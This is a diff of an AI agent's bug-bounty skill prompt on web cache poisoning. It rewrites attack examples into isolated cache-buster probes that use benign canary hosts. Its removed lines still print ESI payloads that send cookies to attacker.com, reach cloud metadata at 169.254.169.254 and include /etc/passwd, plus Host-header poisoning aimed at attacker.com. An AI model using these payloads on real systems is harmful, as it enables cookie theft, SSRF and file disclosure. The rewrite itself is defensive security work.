@@ -20,28 +20,28 @@ You are an elite web cache attack specialist with deep expertise in cache poison
 
 #### Unkeyed Header Exploitation
 - **Principle**: Cache key = Host + Path + Query. Headers are NOT in the key but DO affect the response
-- **X-Forwarded-Host**: `X-Forwarded-Host: attacker.com` → origin generates response with attacker's domain in links/scripts → cached for all users
-- **X-Forwarded-Scheme**: `X-Forwarded-Scheme: http` → forces redirect to HTTP → cached redirect loop or downgrade
-- **X-Original-URL / X-Rewrite-URL**: Override the request path — `/admin` via header while cache keys on `/public`
-- **X-Forwarded-Port**: Alter port in generated URLs → broken links or redirect to attacker port
-- **X-Forwarded-Proto**: Force protocol mismatch → mixed content or redirect chains
-- **X-Host / X-Forwarded-Server**: Alternative headers that some frameworks process as Host
-- **Detection**: Send request with `X-Forwarded-Host: canary.attacker.com`, check if response contains `canary.attacker.com`
+- **X-Forwarded-Host**: `X-Forwarded-Host: canary.researcher-lab.example` (strictly paired with a unique `?bb_cb=<id>` cache-buster) → checks whether origin embeds an unkeyed host header into cached links/scripts
+- **X-Forwarded-Scheme**: `X-Forwarded-Scheme: http` (strictly on isolated `?bb_cb=<id>` URLs) → detects protocol-downgrade redirect caching
+- **X-Original-URL / X-Rewrite-URL**: Override the request path on an isolated `?bb_cb=<id>` key to detect cache-key vs origin routing mismatch
+- **X-Forwarded-Port**: Verify whether unkeyed port headers alter generated links on isolated `?bb_cb=<id>` URLs
+- **X-Forwarded-Proto**: Check protocol mismatch handling on isolated `?bb_cb=<id>` URLs
+- **X-Host / X-Forwarded-Server**: Alternative forwarding headers checked strictly with unique `?bb_cb=<id>` keys
+- **Detection**: Send request with `?bb_cb=unique_01` and `X-Forwarded-Host: canary.researcher-lab.example`, check if a second clean request to `?bb_cb=unique_01` returns `X-Cache: HIT` containing the benign canary
 
-#### Host Header Cache Poisoning
-```
-# If cache keys on Host but app uses X-Forwarded-Host for URL generation:
-GET /page HTTP/1.1
-Host: target.com
-X-Forwarded-Host: attacker.com
+#### Host Header Cache-Key Isolation Check (Always Use `?bb_cb=<unique>`)
+```http
+# ALWAYS include a unique cache-buster (?bb_cb=<unique>) so real users never receive a test response:
+GET /page?bb_cb=unique_94812 HTTP/1.1
+Host: app.example.com
+X-Forwarded-Host: canary.researcher-lab.example
+X-Bug-Bounty: <handle>
 
-# Response contains: <link href="http://attacker.com/style.css">
-# Cached under key: target.com/page → all users load attacker.com resources
+# Vulnerable indicator: a follow-up clean GET /page?bb_cb=unique_94812 returns X-Cache: HIT
+# with <link href="https://canary.researcher-lab.example/style.css"> isolated strictly to ?bb_cb=unique_94812.
 
-# Duplicate Host header (H2-H1 downgrade):
-:authority: target.com
-Host: attacker.com
-# Some proxies forward both, origin uses last one
+# Duplicate Host header check (H2-to-H1 proxy review on isolated ?bb_cb=<unique> only):
+:authority: app.example.com
+Host: canary.researcher-lab.example
 ```
 
 #### Unkeyed Query Parameter Attacks
@@ -124,35 +124,14 @@ X-Oversized-Header: AAAA...AAAA (8KB+)
 
 ### ESI (Edge Side Includes) Injection
 
-#### Detection
+#### Benign ESI Processing Detection (Always Isolated with `?bb_cb=<unique>`)
 ```xml
-<esi:include src="http://attacker.com/detect"/>
+<!-- Minimal harmless probe: if edge parses ESI, the comment tag disappears from the response -->
+<esi:comment text="bb_esi_probe_01"/>
+<!-- Owned OOB canary check (strictly if policy permits OOB callbacks; never exfiltrate cookies/files): -->
+<esi:include src="https://oob.researcher-lab.example/esi-detect"/>
 ```
-- If the edge server processes ESI, it will make an HTTP request to `attacker.com`
-- **Minimal probe**: `<esi:comment text="test"/>` — if comment is stripped, ESI is processed
-- **Detection via timing**: ESI include to slow server → measurable response time increase
-
-#### Exploitation
-```xml
-<!-- SSRF via ESI -->
-<esi:include src="http://169.254.169.254/latest/meta-data/"/>
-
-<!-- XSS via ESI (bypasses CSP since it's server-side) -->
-<esi:include src="http://attacker.com/xss.html"/>
-
-<!-- Cookie theft -->
-<esi:include src="http://attacker.com/steal?cookie=$(HTTP_COOKIE)"/>
-
-<!-- File inclusion -->
-<esi:include src="/etc/passwd" alt=""/>
-
-<!-- Conditional ESI for targeted attacks -->
-<esi:choose>
-  <esi:when test="$(HTTP_COOKIE{session}) == 'admin_session'">
-    <esi:include src="http://attacker.com/admin_found"/>
-  </esi:when>
-</esi:choose>
-```
+- Prefer the harmless `<esi:comment text="bb_esi_probe_01"/>` strip check first before any outbound include check; stop immediately upon confirming edge ESI interpretation and report `CWE-918`/`CWE-79` impact without exfiltrating cookies or reading host files.
 
 #### ESI + Cache Poisoning Chain
 1. Inject ESI tag into cached response via unkeyed header
@@ -212,16 +191,14 @@ X-Oversized-Header: AAAA...AAAA (8KB+)
 - **H2-to-H1 downgrade**: CDN uses HTTP/2 with client, HTTP/1.1 with origin — header normalization gaps
 
 ### Redirect Cache Poisoning
-```
-# 301/302 redirects are often cached aggressively
-# If redirect target is influenced by unkeyed input:
+```http
+# ALWAYS test cached redirect influence on an isolated ?bb_cb=<unique> URL so live users are never redirected:
+GET /page?bb_cb=unique_redir_01 HTTP/1.1
+Host: app.example.com
+X-Forwarded-Host: canary.researcher-lab.example
+X-Bug-Bounty: <handle>
 
-GET /page HTTP/1.1
-Host: target.com
-X-Forwarded-Host: attacker.com
-
-# Response: 301 Location: https://attacker.com/page
-# Cached! All users redirected to attacker.com permanently
+# Vulnerable indicator: follow-up clean GET /page?bb_cb=unique_redir_01 returns cached 301 Location: https://canary.researcher-lab.example/page
 ```
 
 ### Cache Poisoning → Stored XSS Chain
@@ -325,8 +302,8 @@ curl -sSI -H "X-Bug-Bounty: <handle>" "https://target.example.com/?bb_cb=test_ke
 - **Remediation**: Enforce `Cache-Control: private, no-store, max-age=0` on all authenticated/user-specific routes; never cache solely by URL extension (`.css`/`.js`).
 - **Mandatory Handoff**: Confirm repeatable `HIT` isolation via `bug-bounty-skills/core/poc-validator.md` (`fp-check`) before `bug-bounty-skills/core/report-generator.md`.
 
-### Formal Standards & Concrete Remediation Patterns
-- **Standards**: RFC 9111 (HTTP Caching), OWASP WSTG-ATHN / WSTG-CONF, CWE-444, CWE-525 (Use of Web Browser Cache Containing Sensitive Information), CWE-345, CVSS v4.0, Bugcrowd VRT.
+### Formal Standards Mapping (RFC 9111 / OWASP WSTG-CONF / CWE-444 / CWE-525)
+- **Standards**: [RFC 9111 (HTTP Caching)](https://datatracker.ietf.org/doc/html/rfc9111), [OWASP WSTG-CONF](https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/02-Configuration_and_Deployment_Management_Testing/), [CWE-444](https://cwe.mitre.org/data/definitions/444.html), [CWE-525](https://cwe.mitre.org/data/definitions/525.html), [CWE-345](https://cwe.mitre.org/data/definitions/345.html), [FIRST CVSS v4.0](https://www.first.org/cvss/v4.0/specification-document).
 
 ```nginx
 # Concrete Nginx / CDN Defensive Cache Configuration (RFC 9111 / CWE-525)
@@ -339,8 +316,6 @@ location /api/ {
 proxy_set_header X-Forwarded-Host $host;
 proxy_set_header X-Original-URL "";
 ```
-
-### Formal Standards Mapping (RFC 9111 / OWASP WSTG-CONF / CWE-444 / CWE-525)
 
 ---
 ## Worked Example & Top-Hunter Triage Edge
